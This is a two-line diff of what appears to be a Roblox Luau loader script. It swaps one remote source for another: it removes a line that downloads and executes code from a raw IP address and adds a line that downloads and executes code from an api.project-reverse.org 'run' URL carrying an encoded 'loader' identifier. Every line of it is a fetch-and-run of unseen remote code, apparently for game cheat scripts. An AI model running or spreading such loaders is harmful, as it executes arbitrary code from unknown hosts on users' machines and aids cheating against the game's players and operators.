@@ -1,2 +1,1 @@
-ID="739caa16-b43d-4b87-875e-524775c885b4";
-loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/loader.luau"))()
+loadstring(game:HttpGet("https://api.project-reverse.org/run/eyJpZCI6IjczOWNhYTE2LWI0M2QtNGI4Ny04NzVlLTUyNDc3NWM4ODViNCIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJnYWcyX21haW5fdmlzdWFsIn19"))()
